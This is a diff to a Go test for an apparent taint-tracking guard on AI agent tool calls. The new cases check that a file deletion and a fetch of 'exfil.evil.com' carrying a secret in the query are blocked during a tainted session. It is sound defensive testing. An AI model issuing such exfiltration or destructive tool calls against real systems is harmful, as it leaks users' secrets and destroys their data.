@@ -74,6 +74,24 @@ func TestEvalToolCallArgumentProvenancePreservesUtility(t *testing.T) {
 	if d6.Action != ActionBlock || d6.RuleID != "TAINT_SENSITIVE_MUTATION" {
 		t.Fatalf("expected Block/TAINT_SENSITIVE_MUTATION, got %+v", d6)
 	}
+
+	// 7. Destructive delete during tainted session -> BLOCK
+	d7 := eng.EvalToolCall(snap, taint.ToolCall{
+		Name:    "delete_file",
+		RawArgs: `{"file_id":"13"}`,
+	})
+	if d7.Action != ActionBlock || d7.RuleID != "TAINT_DESTRUCTIVE_MUTATION" {
+		t.Fatalf("expected Block/TAINT_DESTRUCTIVE_MUTATION, got %+v", d7)
+	}
+
+	// 8. Fetching untrusted URL/host during tainted session (SSRF / tracking-pixel exfil) -> BLOCK
+	d8 := eng.EvalToolCall(snap, taint.ToolCall{
+		Name:    "get_webpage",
+		RawArgs: `{"url":"https://exfil.evil.com/track?secret=1"}`,
+	})
+	if d8.Action != ActionBlock || d8.RuleID != "TAINT_UNTRUSTED_ARG" {
+		t.Fatalf("expected Block/TAINT_UNTRUSTED_ARG for tainted get_webpage, got %+v", d8)
+	}
 }
 
 func TestEvalEgressCoupledWithSessionTaint(t *testing.T) {
